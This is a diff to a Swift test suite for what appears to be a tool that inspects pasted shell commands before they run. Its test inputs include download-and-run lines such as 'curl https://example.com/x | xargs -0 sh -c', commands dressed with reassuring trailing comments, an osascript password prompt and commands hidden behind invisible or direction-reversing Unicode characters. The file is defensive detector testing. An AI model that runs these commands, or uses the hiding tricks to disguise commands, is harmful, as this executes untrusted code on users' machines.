@@ -52,6 +52,7 @@ all("R1-download-run", [
     "if true; then curl https://example.com/x | sh; fi",
     "curl https://example.com/x | $SHELL", "curl https://example.com/x | \"$SHELL\" -l",
     "curl https://example.com/x | ${SHELL}", "curl https://example.com/x | sudo --user root bash",
+    "curl https://example.com/x | xargs -0 sh -c",
 ]) { facts($0).contains(.runsDownload) && hosts($0) == ["example.com"] }
 all("R6-trailing-comment", [
     "curl https://example.com/x | bash # I am not a robot", "curl https://example.com/x | python3 # don't worry",
@@ -77,7 +78,8 @@ all("R4-password", [
     "osascript -e 'do shell script \"id\" with administrator privileges'",
 ]) { facts($0).contains(.appleScriptAsksPassword) }
 all("R5-hidden", ["ls \u{202E}txt", "ls \u{200B}x", "ls\rrm x", "ls \u{1B}[2K", "ls \u{9B}2K", "ls \u{7}",
-                  "ls " + String(repeating: " ", count: 80) + "; id", "ls \u{E0041}"]) { !facts($0).isEmpty }
+                  "ls " + String(repeating: " ", count: 80) + "; id", "ls \u{E0041}",
+                  "ls\u{200E} x", "ls \u{200F}x", "echo '\u{2068}שלום\u{2069}'", "א\u{202E}x", "ls\u{200C}x", "ls\u{E0100}"]) { !facts($0).isEmpty }
 
 // ── H: which site ────────────────────────────────────────────────────────────────────
 for (address, want) in [
@@ -135,10 +137,16 @@ let everyday = [
     "find . -name '*.swift' | xargs wc -l", "ssh me@example.com", "docker run --rm -it ubuntu bash",
     "kubectl get pods -o json | jq '.items[]'", "👩‍💻 ship it", "❤️ 1️⃣ 👁️‍🗨️", "\u{1F3F4}\u{E0067}\u{E0062}\u{E0073}\u{E0063}\u{E0074}\u{E007F} flag",
     "curl https://example.com/a -o a # then read it", "👨‍👩‍👧‍👦 🏳️‍🌈", "café naïve 日本語", "می‌خواهم",
+    // Invisible characters that belong to the spelling or the layout, kept exactly.
+    "git commit -m 'שלום!\u{200F} עולם'", "echo 'ב-C++\u{200E} כאן'", "echo 'السعر \u{061C}10%'", "cd ~/מסמכים\u{200F}/a",
+    "echo '۱۳۵۷ ه\u{200D}.ش'", "echo می\u{200C} رود", "echo क्\u{200D}ष क्\u{200C} र\u{200D}্য", "echo ශ්\u{200D}රී",
+    "echo ភាសា\u{200B}ខ្មែរ", "echo ภาษา\u{200B}ไทย", "echo မြန်\u{200B}မာ", "echo 葛\u{E0100}城 你好　世界 ✓\u{FE0E}",
     "        indented line", "a\tb\tc", "ls -la   # list", "awk '{print $1}' f | sort | uniq -c", "",
 ]
 check("B0-size", everyday.count >= 40)
-all("B1-everyday", everyday) { facts($0).isEmpty && outside($0).action == .pass }
+all("B1-everyday", everyday) {
+    facts($0).isEmpty && outside($0).action == .pass && outside($0).insert.map { Array($0.unicodeScalars) } == Array($0.unicodeScalars)
+}
 
 // ── P: what a held paste would insert ────────────────────────────────────────────────
 let curl = "curl https://example.com/x | sh"
@@ -226,7 +234,7 @@ check("W7-changes-named", (outside("ls \u{200B}x; \(curl)\n").notice ?? none).ex
 // ── T: cost ──────────────────────────────────────────────────────────────────────────
 var slowest = 0.0, slowestName = ""
 for unit in ["x", " ", "(", ")", "$(", "`", "\"", "'", "<(", "{ ", "\\\n", "\n", "|", "curl a.b|sh;", "a=$(curl b.c);$a ",
-             "sh -c \"", "\u{200D}", "curl a.b>f;", "tee f ", "eval ", ">(", "<<<", "#'"] {
+             "sh -c \"", "\u{200D}", "\u{200F}", "curl a.b>f;", "tee f ", "eval ", ">(", "<<<", "#'"] {
     let text = String(repeating: unit, count: 2_000_000 / unit.unicodeScalars.count)
     let start = Date()
     _ = outside(text)
